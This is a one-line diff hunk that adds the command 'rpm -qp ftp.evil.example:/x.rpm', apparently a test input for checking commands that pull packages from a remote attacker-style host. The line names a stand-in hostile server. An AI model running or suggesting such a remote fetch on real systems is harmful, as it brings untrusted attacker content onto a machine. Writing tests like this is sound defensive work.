@@ -1,0 +1,1 @@
+rpm -qp ftp.evil.example:/x.rpm
